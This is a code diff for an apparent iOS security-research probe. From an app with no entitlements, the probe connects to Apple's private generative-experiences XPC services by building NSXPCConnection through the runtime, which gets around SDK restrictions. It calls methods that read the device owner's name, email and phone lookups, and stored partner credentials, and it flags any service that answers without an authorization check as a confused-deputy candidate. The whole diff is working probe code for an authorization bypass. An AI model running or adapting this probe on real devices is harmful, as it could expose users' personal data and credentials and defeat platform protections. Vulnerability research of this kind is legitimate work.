@@ -35,6 +35,7 @@
 #import <fcntl.h>
 #import <string.h>
 #import <objc/runtime.h>
+#import <objc/message.h>
 #import <mach/bootstrap.h>
 #import <mach/mach.h>
 #import <unistd.h>
@@ -42,7 +43,7 @@
 typedef char p196_name_t[128];
 extern kern_return_t bootstrap_look_up(mach_port_t, p196_name_t, mach_port_t *);
 
-#define P196_BUILD @"p196-gex-doorrecon-v2-bootstrap"
+#define P196_BUILD @"p196-gex-doorrecon-v3-gatedcalls"
 #define P196_SERVICE @"com.apple.generativeexperiences.externaltextcomposition"
 
 static const char *p196_frameworks[] = {
@@ -194,6 +195,103 @@ static BOOL p196_f2_selector(NSString *sel) {
     L(@"  next: the gated v2 (Documents/p196_arm.txt) — benign empty-argument calls "
       @"into the F2 candidates; F1 = any method answering WITHOUT an audit-token "
       @"rejection (the siriactionsd signature). hasKread=NO (kread32 gate).");
+    /* ---- C (v3, GATED by Documents/p196_arm.txt): benign READ invocations ----
+       F1 test: does a method answer an unentitled app without an audit-token
+       rejection (the siriactionsd signature)? Targets are READS only:
+       SystemRetrieval PII lookups (device owner name / email / phone) and the
+       credential-storage read. The connection is built by runtime-dispatching
+       NSXPCConnection's initializer (the SDK marks it unavailable on iOS; the
+       class and method exist at runtime) and the interface from the REAL
+       runtime protocol, so wire signatures cannot be ours to get wrong. */
+    if (![[NSFileManager defaultManager] fileExistsAtPath:
+            [docs stringByAppendingPathComponent:@"p196_arm.txt"]]) {
+        L(@"[arm] p196_arm.txt ABSENT — invocation stage SKIPPED (recon only). "
+          @"Create Documents/p196_arm.txt + fresh process for the gated calls.");
+        if (lfd >= 0) { fcntl(lfd, F_FULLFSYNC); close(lfd); }
+        return log;
+    }
+    L(@"--- C: GATED benign READ invocations (p196_arm.txt present) ---");
+    {
+        /* candidate services: externaltextcomposition is census-LIVE; the
+           sibling Server classes imply sibling mach endpoints — probe them. */
+        NSArray *svcNames = @[
+            @"com.apple.generativeexperiences.externaltextcomposition",
+            @"com.apple.generativeexperiences.summarization",
+            @"com.apple.generativeexperiences.systemretrieval",
+            @"com.apple.generativeexperiences.session",
+            @"com.apple.generativeexperiences.availability",
+        ];
+        kern_return_t (*pBoot)(mach_port_t, p196_name_t, mach_port_t *) =
+            (kern_return_t (*)(mach_port_t, p196_name_t, mach_port_t *))dlsym(RTLD_DEFAULT, "bootstrap_look_up");
+        Class connCls = NSClassFromString(@"NSXPCConnection");
+        if (!pBoot || !connCls) {
+            L(@"  STOP: bootstrap/NSXPCConnection unavailable");
+        } else for (NSString *svc in svcNames) {
+            p196_name_t nm;
+            strncpy(nm, svc.UTF8String, sizeof(nm) - 1); nm[sizeof(nm)-1] = 0;
+            mach_port_t mp = MACH_PORT_NULL;
+            kern_return_t bkr = pBoot(bootstrap_port, nm, &mp);
+            if (mp != MACH_PORT_NULL) mach_port_deallocate(mach_task_self(), mp);
+            L([NSString stringWithFormat:@"  service %@ bootstrap kr=0x%x %@", svc, bkr,
+               bkr == 0 ? @"LIVE" : @"(not vended — skipped)"]);
+            if (bkr != 0) continue;
+            /* the benign read table: protocol name -> method selector */
+            NSArray *reads = @[
+                @[ @"GenerativeModels.SystemRetrievalXPCProtocol", @"deviceOwnerNameWith:" ],
+                @[ @"GenerativeModels.SystemRetrievalXPCProtocol", @"emailAddressLookupWithEmail:" ],
+                @[ @"GenerativeModels.SystemRetrievalXPCProtocol", @"phoneNumberLookupWithPhone:" ],
+                @[ @"GenerativeModelsFoundation.ExternalPartnerCredentialStorageXPCServiceProtocol", @"readDataWithRequestData:" ],
+            ];
+            for (NSArray *rd in reads) {
+                NSString *protoName = rd[0], *selName = rd[1];
+                Protocol *proto = NSProtocolFromString(protoName);
+                if (!proto) { L([NSString stringWithFormat:@"    %@ — protocol absent at runtime", protoName]); continue; }
+                Class ifaceCls = NSClassFromString(@"NSXPCInterface");
+                id iface = [ifaceCls performSelector:NSSelectorFromString(@"interfaceWithProtocol:") withObject:(id)proto];
+                id conn = [[connCls alloc] performSelector:NSSelectorFromString(@"initWithMachServiceName:options:")
+                                                 withObject:svc withObject:nil];
+                if (!conn) { L([NSString stringWithFormat:@"    %@ — connection create FAILED", svc]); continue; }
+                [conn performSelector:@selector(setRemoteObjectInterface:) withObject:iface];
+                [conn performSelector:NSSelectorFromString(@"resume")];
+                /* reply capture: a shared result string set by the reply block */
+                __block NSMutableString *replyLog = [NSMutableString string];
+                __block volatile int replied = 0;
+                id proxy = [conn performSelector:NSSelectorFromString(@"remoteObjectProxyWithErrorHandler:")
+                                       withObject:^(NSError *e) {
+                    [replyLog appendFormat:@"ERR-REPLY domain=%@ code=%ld %@", e.domain, (long)e.code, e.localizedDescription];
+                    replied = 1;
+                }];
+                id arg = [selName hasPrefix:@"email"] ? @"" :
+                         [selName hasPrefix:@"phone"] ? @"" :
+                         [selName hasPrefix:@"readData"] ? [NSDictionary dictionary] : nil;
+                L([NSString stringWithFormat:@"    CALL %@.%@ (arg=%@)", protoName, selName,
+                   arg == nil ? @"nil" : [arg description]]);
+                if (arg == nil) {
+                    void (^blk)(NSString *) = ^(NSString *r) {
+                        [replyLog appendFormat:@"REPLY: %@", r ?: @"(nil)"];
+                        replied = 1;
+                    };
+                    ((void (*)(id, SEL, void (^)(NSString *)))objc_msgSend)(proxy, NSSelectorFromString(selName), blk);
+                } else {
+                    void (^blk)(id) = ^(id r) {
+                        [replyLog appendFormat:@"REPLY: %@", r ? [r description] : @"(nil)"];
+                        replied = 1;
+                    };
+                    void (*send2)(id, SEL, id, void (^)(id)) = (void (*)(id, SEL, id, void (^)(id)))objc_msgSend;
+                    send2(proxy, NSSelectorFromString(selName), arg, blk);
+                }
+                for (int i = 0; i < 40 && !replied; i++) usleep(100000);
+                L([NSString stringWithFormat:@"      -> %@ %@", replied ? @"ANSWERED" : @"TIMEOUT",
+                   replied ? replyLog : @"(no reply in 4 s — gated or slow)"]);
+                if (replied && [replyLog hasPrefix:@"REPLY:"]) {
+                    L(@"      *** F1 CANDIDATE: the method ANSWERED an unentitled app "
+                      @"with a payload (no audit-token rejection). Record for the deputy card. ***");
+                }
+                [conn performSelector:@selector(invalidate)];
+            }
+        }
+    }
+    L(@"hasKread=NO. One tap per force-quit (gated stage).");
     if (lfd >= 0) { fcntl(lfd, F_FULLFSYNC); close(lfd); }
     return log;
 }
